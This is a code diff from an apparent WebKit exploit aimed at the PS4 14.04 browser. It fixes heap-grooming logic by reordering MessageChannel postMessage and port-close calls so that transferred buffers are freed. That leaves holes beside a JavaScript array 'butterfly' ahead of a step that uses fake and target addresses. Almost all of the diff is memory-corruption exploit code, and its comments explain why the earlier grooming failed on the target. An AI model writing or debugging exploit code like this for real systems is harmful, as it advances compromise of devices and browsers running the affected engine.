@@ -159,7 +159,7 @@ const CORE_MEM_WITHOUT_CARRIER =
   DRAIN_COUNT * DRAIN_SIZE +
   SLAB_SIZE +
   BUTTERFLY_HOLE_SIZE * 2 +
-  SEPARATOR_SIZE +
+  SEPARATOR_SIZE * 2 +
   EARLY_HOLE_SIZE +
   GUARD_SIZE +
   PREDECESSOR_SIZE +
@@ -1219,16 +1219,19 @@ function loadHistoryCritical() {
 function runGroomAndLoad() {
   try {
     emit("SSV-GROOM-ENTER", `n=${DRAIN_COUNT}`);
+    // Post to OPEN port first, then close to flush the queue and free the backing
+    // store. Pre-closing before postMessage silently drops the transfer on PS4
+    // 14.04 WebKit — the slab/holes are never freed so the butterfly has no hole.
     const channel = new MessageChannel();
-    channel.port1.close();
-    channel.port2.close();
 
     for (let i = 0; i < DRAIN_COUNT; ++i)
       keepAlive[keepIndex++] = buffer(DRAIN_SIZE);
 
     let slab = buffer(SLAB_SIZE);
-    channel.port1.postMessage(0, [slab]);
+    channel.port1.postMessage(0, [slab]); // transfer to open port
     slab = null;
+    channel.port1.close(); // closing port2 flushes its queue → slab freed
+    channel.port2.close();
 
     const butterflyHole1 = buffer(BUTTERFLY_HOLE_SIZE);
     const separator2 = buffer(SEPARATOR_SIZE); // block bfly1+bfly2 coalescing
@@ -1251,12 +1254,15 @@ function runGroomAndLoad() {
 
     criticalBarrier(fakeAddress, targetAddress);
 
-    channel.port1.postMessage(0, [
+    const channel2 = new MessageChannel();
+    channel2.port1.postMessage(0, [
       butterflyHole1,
       butterflyHole2,
       earlyHole,
       finalHole,
     ]);
+    channel2.port1.close(); // closing port2 flushes its queue → holes freed
+    channel2.port2.close();
     loadHistoryCritical();
 
     
